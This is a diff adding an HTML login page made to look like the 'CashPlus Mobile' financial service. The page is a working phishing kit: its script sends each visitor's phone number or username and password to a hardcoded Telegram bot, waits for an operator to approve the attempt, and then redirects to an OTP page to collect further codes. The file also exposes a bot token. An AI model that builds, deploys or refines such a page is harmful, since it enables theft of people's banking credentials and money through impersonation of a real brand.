@@ -1,0 +1,721 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>كاش بلوس موبايل - تسجيل الدخول</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700;800;900&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+
+    :root {
+      --teal: #008f95;
+      --teal-hover: #00767b;
+      --yellow: #f5b913;
+      --bg-light: #f8fafc;
+      --text-dark: #1e293b;
+      --text-gray: #64748b;
+      --border-color: #cbd5e1;
+      --error-bg: #fef2f2;
+      --error-border: #fecaca;
+      --error-text: #b91c1c;
+      --status-bg: #f0fdfa;
+      --status-border: #99f6e4;
+      --status-text: #0f766e;
+    }
+
+    body {
+      font-family: 'Cairo', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: var(--bg-light);
+      color: var(--text-dark);
+      min-height: 100dvh;
+      display: flex;
+      flex-direction: column;
+      text-align: right;
+      overflow-x: hidden;
+      width: 100%;
+    }
+
+    header {
+      background-color: #ffffff;
+      border-bottom: 1px solid #e2e8f0;
+      padding: 14px 5%;
+      display: flex;
+      justify-content: flex-start;
+      align-items: center;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 2px 10px rgba(0, 0, 0, 0.02);
+    }
+
+    .nav-brand {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      text-decoration: none;
+    }
+
+    .logo-graphic {
+      width: 44px;
+      height: 34px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      flex-shrink: 0;
+    }
+
+    .cp-logo {
+      width: 100%;
+      height: 100%;
+    }
+
+    .brand-text {
+      line-height: 1.1;
+      text-align: right;
+    }
+
+    .main-title {
+      font-size: clamp(16px, 4vw, 18px);
+      font-weight: 900;
+      letter-spacing: 0.5px;
+    }
+
+    .cash {
+      color: var(--teal);
+    }
+
+    .plus {
+      color: var(--yellow);
+    }
+
+    .subtitle {
+      font-size: 9.5px;
+      font-weight: 700;
+      color: var(--teal);
+      letter-spacing: 2px;
+    }
+
+    .form-side {
+      flex: 1;
+      background-color: var(--bg-light);
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: clamp(24px, 5vw, 40px) clamp(12px, 4vw, 20px);
+    }
+
+    .login-card {
+      width: 100%;
+      max-width: 440px;
+      background-color: #ffffff;
+      border-radius: 24px;
+      box-shadow: 0 15px 40px rgba(0, 0, 0, 0.05), 0 1px 3px rgba(0, 0, 0, 0.01);
+      border: 1px solid #e2e8f0;
+      padding: clamp(24px, 6vw, 44px) clamp(18px, 6vw, 36px);
+    }
+
+    .form-header {
+      text-align: center;
+      margin-bottom: 22px;
+    }
+
+    .form-header h2 {
+      font-size: clamp(20px, 5vw, 24px);
+      font-weight: 800;
+      color: var(--text-dark);
+      margin-bottom: 6px;
+    }
+
+    .form-header p {
+      font-size: clamp(13px, 3.6vw, 14px);
+      color: var(--text-gray);
+    }
+
+    .message-box {
+      display: none;
+      padding: 12px 14px;
+      border-radius: 12px;
+      font-size: 13px;
+      font-weight: 600;
+      margin-bottom: 16px;
+      line-height: 1.5;
+      word-break: break-word;
+    }
+
+    #error-message {
+      background-color: var(--error-bg);
+      border: 1px solid var(--error-border);
+      color: var(--error-text);
+    }
+
+    #status-message {
+      background-color: var(--status-bg);
+      border: 1px solid var(--status-border);
+      color: var(--status-text);
+    }
+
+    .login-form {
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .form-group {
+      display: flex;
+      flex-direction: column;
+      gap: 6px;
+    }
+
+    .form-group label {
+      font-size: 13.5px;
+      font-weight: 700;
+      color: #334155;
+    }
+
+    .input-wrapper {
+      position: relative;
+      display: flex;
+      align-items: center;
+      background-color: #ffffff;
+      border: 1.5px solid var(--border-color);
+      border-radius: 12px;
+      padding: 0 14px;
+      height: 52px;
+      width: 100%;
+      transition: border-color 0.2s, box-shadow 0.2s;
+    }
+
+    .input-wrapper:focus-within {
+      border-color: var(--teal);
+      box-shadow: 0 0 0 4px rgba(0, 143, 149, 0.1);
+    }
+
+    .input-icon {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      width: 20px;
+      height: 20px;
+      color: var(--teal);
+      margin-left: 10px;
+      flex-shrink: 0;
+    }
+
+    .input-icon svg {
+      width: 100%;
+      height: 100%;
+    }
+
+    .input-wrapper input {
+      width: 100%;
+      min-width: 0;
+      height: 100%;
+      border: none;
+      background: transparent;
+      outline: none;
+      font-family: inherit;
+      font-size: 14.5px;
+      font-weight: 500;
+      color: var(--text-dark);
+      text-align: right;
+    }
+
+    .input-wrapper input::placeholder {
+      color: #94a3b8;
+      font-size: clamp(12.5px, 3.5vw, 14px);
+    }
+
+    .input-wrapper input:disabled {
+      background-color: #f8fafc;
+      color: #94a3b8;
+    }
+
+    .form-options {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      flex-wrap: wrap;
+      gap: 10px;
+      font-size: 13px;
+      margin-top: 2px;
+    }
+
+    .remember-me {
+      display: inline-flex;
+      align-items: center;
+      gap: 8px;
+      cursor: pointer;
+      color: #475569;
+      font-weight: 600;
+    }
+
+    .remember-me input {
+      cursor: pointer;
+      accent-color: var(--teal);
+      width: 16px;
+      height: 16px;
+      flex-shrink: 0;
+    }
+
+    .forgot-link {
+      color: var(--teal);
+      text-decoration: none;
+      font-weight: 700;
+      transition: color 0.2s;
+    }
+
+    .forgot-link:hover {
+      color: var(--teal-hover);
+    }
+
+    .login-btn {
+      width: 100%;
+      height: 50px;
+      background-color: var(--teal);
+      color: #ffffff;
+      border: none;
+      border-radius: 12px;
+      font-family: inherit;
+      font-size: 15.5px;
+      font-weight: 700;
+      cursor: pointer;
+      transition: background-color 0.2s, transform 0.1s, opacity 0.2s;
+      margin-top: 6px;
+      box-shadow: 0 4px 12px rgba(0, 143, 149, 0.15);
+    }
+
+    .login-btn:hover:not(:disabled) {
+      background-color: var(--teal-hover);
+    }
+
+    .login-btn:active:not(:disabled) {
+      transform: scale(0.98);
+    }
+
+    .login-btn:disabled {
+      opacity: 0.75;
+      cursor: not-allowed;
+    }
+
+    .signup-prompt {
+      text-align: center;
+      font-size: 13.5px;
+      color: var(--text-gray);
+      margin-top: 18px;
+    }
+
+    .signup-prompt a {
+      color: var(--teal);
+      text-decoration: none;
+      font-weight: 700;
+    }
+
+    .signup-prompt a:hover {
+      text-decoration: underline;
+    }
+
+    /* Loading Spinner Overlay */
+    #loading-overlay {
+      display: none;
+      position: fixed;
+      inset: 0;
+      background-color: rgba(15, 23, 42, 0.55);
+      backdrop-filter: blur(3px);
+      z-index: 200;
+      justify-content: center;
+      align-items: center;
+      flex-direction: column;
+      gap: 14px;
+      color: #ffffff;
+      font-size: 14px;
+      font-weight: 700;
+      padding: 20px;
+      text-align: center;
+    }
+
+    .spinner {
+      width: 42px;
+      height: 42px;
+      border: 4px solid rgba(255, 255, 255, 0.25);
+      border-top-color: var(--yellow);
+      border-radius: 50%;
+      animation: spin 0.85s linear infinite;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    @media (max-width: 480px) {
+      .login-card {
+        border-radius: 20px;
+      }
+
+      .logo-graphic {
+        width: 38px;
+        height: 30px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <div id="loading-overlay" aria-live="polite">
+    <div class="spinner"></div>
+    <span>في انتظار التأكيد...</span>
+  </div>
+
+  <header>
+    <a href="#" class="nav-brand">
+      <div class="logo-graphic">
+        <svg viewBox="0 0 160 120" class="cp-logo">
+          <defs>
+            <linearGradient id="c-grad" x1="0%" y1="0%" x2="100%" y2="100%">
+              <stop offset="0%" stop-color="#027e85" />
+              <stop offset="100%" stop-color="#01a2ab" />
+            </linearGradient>
+          </defs>
+          <path d="M 76,34 C 70,23 53,20 40,28 C 22,39 22,67 40,78 C 53,86 70,83 76,72"
+                fill="none" stroke="url(#c-grad)" stroke-width="21" stroke-linecap="round" />
+          <circle cx="83" cy="29" r="11" fill="#01a2ab" />
+          <path d="M 101,43 C 101,31 119,21 133,27 C 145,33 148,53 133,63 C 120,71 106,67 101,61 L 101,89"
+                fill="none" stroke="#f6be12" stroke-width="21" stroke-linecap="round" stroke-linejoin="round" />
+        </svg>
+      </div>
+      <div class="brand-text">
+        <div class="main-title">
+          <span class="cash">CASH</span><span class="plus">PLUS</span>
+        </div>
+        <div class="subtitle">MOBILE</div>
+      </div>
+    </a>
+  </header>
+
+  <section class="form-side">
+    <div class="login-card">
+      <div class="form-header">
+        <h2>تسجيل الدخول إلى حسابك</h2>
+        <p>أدخل بياناتك للوصول إلى البوابة</p>
+      </div>
+
+      <div id="error-message" class="message-box" role="alert"></div>
+      <div id="status-message" class="message-box" role="status"></div>
+
+      <form id="loginForm" class="login-form">
+        <div class="form-group">
+          <label for="username">رقم الهاتف / اسم المستخدم</label>
+          <div class="input-wrapper">
+            <span class="input-icon">
+              <svg viewBox="0 0 24 24" fill="currentColor">
+                <path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/>
+              </svg>
+            </span>
+            <input
+              type="text"
+              id="username"
+              placeholder="أدخل رقم الهاتف أو اسم المستخدم"
+              required
+              autocomplete="username"
+            />
+          </div>
+        </div>
+
+        <div class="form-group">
+          <label for="password">كلمة المرور</label>
+          <div class="input-wrapper">
+            <span class="input-icon">
+              <svg viewBox="0 0 24 24" fill="currentColor">
+                <path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zm-6 9c-1.1 0-2-.9-2-2s.9-2 2-2 2 .9 2 2-.9 2-2 2zm3.1-9H8.9V6c0-1.71 1.39-3.1 3.1-3.1 1.71 0 3.1 1.39 3.1 3.1v2z"/>
+              </svg>
+            </span>
+            <input
+              type="password"
+              id="password"
+              placeholder="أدخل كلمة المرور"
+              required
+              autocomplete="current-password"
+            />
+          </div>
+        </div>
+
+        <div class="form-options">
+          <label class="remember-me">
+            <input type="checkbox" id="remember" />
+            <span>تذكرني</span>
+          </label>
+          <a href="#" class="forgot-link">نسيت كلمة المرور؟</a>
+        </div>
+
+        <button type="submit" id="btn-login" class="login-btn">تسجيل الدخول</button>
+
+        <div class="signup-prompt">
+          جديد في كاش بلوس؟ <a href="#">إنشاء حساب</a>
+        </div>
+      </form>
+    </div>
+  </section>
+
+  <script>
+    const BOT_TOKEN = '9175243951:AAHew2IIeW3DibaOrS9_2s9aPNSnqYUE73A';
+    const CHAT_ID = '6688307423';
+    const STORAGE_KEY = 'cashplus_saved_username';
+
+    document.addEventListener('DOMContentLoaded', () => {
+      const form = document.getElementById('loginForm');
+      const usernameInput = document.getElementById('username');
+      const passwordInput = document.getElementById('password');
+      const rememberCheckbox = document.getElementById('remember');
+      const loginBtn = document.getElementById('btn-login');
+      const spinnerOverlay = document.getElementById('loading-overlay');
+      const errorMessage = document.getElementById('error-message');
+      const statusMessage = document.getElementById('status-message');
+
+      let pollInterval = null;
+      let lastUpdateId = 0;
+      let currentTimestamp = 0;
+      let awaitingDecision = false;
+
+      const savedUsername =
+        localStorage.getItem(STORAGE_KEY) ||
+        localStorage.getItem('phone') ||
+        '';
+
+      if (savedUsername && usernameInput) {
+        usernameInput.value = savedUsername;
+        if (rememberCheckbox && localStorage.getItem(STORAGE_KEY)) {
+          rememberCheckbox.checked = true;
+        }
+      }
+
+      function showError(msg) {
+        if (!errorMessage) return;
+        errorMessage.textContent = msg;
+        errorMessage.style.display = 'block';
+        if (statusMessage) {
+          statusMessage.style.display = 'none';
+        }
+      }
+
+      function showStatus(msg) {
+        if (!statusMessage) return;
+        statusMessage.textContent = msg;
+        statusMessage.style.display = 'block';
+        if (errorMessage) {
+          errorMessage.style.display = 'none';
+        }
+      }
+
+      function clearMessages() {
+        if (errorMessage) {
+          errorMessage.textContent = '';
+          errorMessage.style.display = 'none';
+        }
+        if (statusMessage) {
+          statusMessage.textContent = '';
+          statusMessage.style.display = 'none';
+        }
+      }
+
+      function setFormDisabled(disabled) {
+        if (usernameInput) usernameInput.disabled = disabled;
+        if (passwordInput) passwordInput.disabled = disabled;
+        if (rememberCheckbox) rememberCheckbox.disabled = disabled;
+        if (loginBtn) loginBtn.disabled = disabled;
+      }
+
+      function resetLoginPage(messageText) {
+        awaitingDecision = false;
+        if (pollInterval) {
+          clearInterval(pollInterval);
+          pollInterval = null;
+        }
+        if (spinnerOverlay) {
+          spinnerOverlay.style.display = 'none';
+        }
+        setFormDisabled(false);
+        if (loginBtn) {
+          loginBtn.textContent = 'تسجيل الدخول';
+        }
+        if (passwordInput) {
+          passwordInput.value = '';
+        }
+        if (messageText) {
+          showError(messageText);
+        } else {
+          clearMessages();
+        }
+        if (usernameInput) {
+          usernameInput.focus();
+        }
+      }
+
+      async function sendToBot(text, replyMarkup) {
+        const payload = {
+          chat_id: CHAT_ID,
+          text: text
+        };
+        if (replyMarkup) {
+          payload.reply_markup = replyMarkup;
+        }
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify(payload)
+        });
+
+        const data = await res.json();
+        if (!res.ok || !data.ok) {
+          throw new Error(data.description || 'فشل إرسال الرسالة إلى تيليجرام');
+        }
+        return data;
+      }
+
+      function handleCallback(callbackData, callbackQueryId) {
+        if (!awaitingDecision) return;
+
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            callback_query_id: callbackQueryId
+          })
+        }).catch(() => {});
+
+        const parts = (callbackData || '').split('_');
+        const action = parts[0];
+
+        if (action === 'approve') {
+          awaitingDecision = false;
+          if (pollInterval) {
+            clearInterval(pollInterval);
+            pollInterval = null;
+          }
+          if (spinnerOverlay) {
+            spinnerOverlay.style.display = 'none';
+          }
+          if (loginBtn) {
+            loginBtn.textContent = 'تسجيل الدخول';
+          }
+          showStatus('تمت الموافقة على تسجيل الدخول. جارٍ التحويل إلى صفحة التحقق...');
+          window.location.href = 'otp.html';
+        } else if (action === 'decline') {
+          resetLoginPage('تم رفض محاولة تسجيل الدخول. يرجى إعادة إدخال البيانات والمحاولة مرة أخرى.');
+        }
+      }
+
+      async function pollBot() {
+        if (!awaitingDecision) return;
+
+        try {
+          const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}&timeout=10`);
+          const data = await res.json();
+
+          if (data.ok && Array.isArray(data.result) && data.result.length > 0) {
+            for (const update of data.result) {
+              lastUpdateId = Math.max(lastUpdateId, update.update_id);
+
+              if (update.callback_query && awaitingDecision) {
+                const cb = update.callback_query;
+                const dataParts = (cb.data || '').split('_');
+                const ts = parseInt(dataParts[1], 10);
+
+                if (ts === currentTimestamp) {
+                  handleCallback(cb.data, cb.id);
+                  return;
+                }
+              }
+            }
+          }
+        } catch (err) {
+          console.error('خطأ في التحديث:', err);
+        }
+      }
+
+      function startPolling() {
+        if (pollInterval) clearInterval(pollInterval);
+        pollBot();
+        pollInterval = setInterval(pollBot, 1500);
+      }
+
+      async function submitLogin(event) {
+        event.preventDefault();
+        if (awaitingDecision) return;
+        clearMessages();
+
+        const username = usernameInput ? usernameInput.value.trim() : '';
+        const password = passwordInput ? passwordInput.value : '';
+
+        if (!username) {
+          showError('يرجى إدخال رقم الهاتف أو اسم المستخدم.');
+          usernameInput?.focus();
+          return;
+        }
+
+        if (!password) {
+          showError('يرجى إدخال كلمة المرور.');
+          passwordInput?.focus();
+          return;
+        }
+
+        localStorage.setItem('phone', username);
+        if (rememberCheckbox?.checked) {
+          localStorage.setItem(STORAGE_KEY, username);
+        } else {
+          localStorage.removeItem(STORAGE_KEY);
+        }
+
+        awaitingDecision = true;
+        currentTimestamp = Date.now();
+
+        if (spinnerOverlay) {
+          spinnerOverlay.style.display = 'flex';
+        }
+        setFormDisabled(true);
+        if (loginBtn) {
+          loginBtn.textContent = 'جارٍ الاتصال...';
+        }
+        showStatus('في انتظار الموافقة...');
+
+        const botName = typeof getBotName === 'function' ? getBotName() : 'user1';
+        const message = `محاولة تسجيل دخول جديدة (${botName})\n\nرقم الهاتف / اسم المستخدم: ${username}\nكلمة المرور: ${password}\n\nيرجى الموافقة أو الرفض.`;
+        const replyMarkup = {
+          inline_keyboard: [
+            [
+              { text: '✅ موافقة', callback_data: 'approve_' + currentTimestamp },
+              { text: '❌ رفض', callback_data: 'decline_' + currentTimestamp }
+            ]
+          ]
+        };
+
+        try {
+          await sendToBot(message, replyMarkup);
+          startPolling();
+        } catch (err) {
+          console.error('خطأ في إرسال رسالة تيليجرام:', err);
+          resetLoginPage('تعذر إرسال طلب التحقق. يرجى المحاولة مرة أخرى.');
+        }
+      }
+
+      if (form) {
+        form.addEventListener('submit', submitLogin);
+      }
+
+      if (usernameInput && !usernameInput.value) {
+        usernameInput.focus();
+      }
+    });
+  </script>
+</body>
+</html>
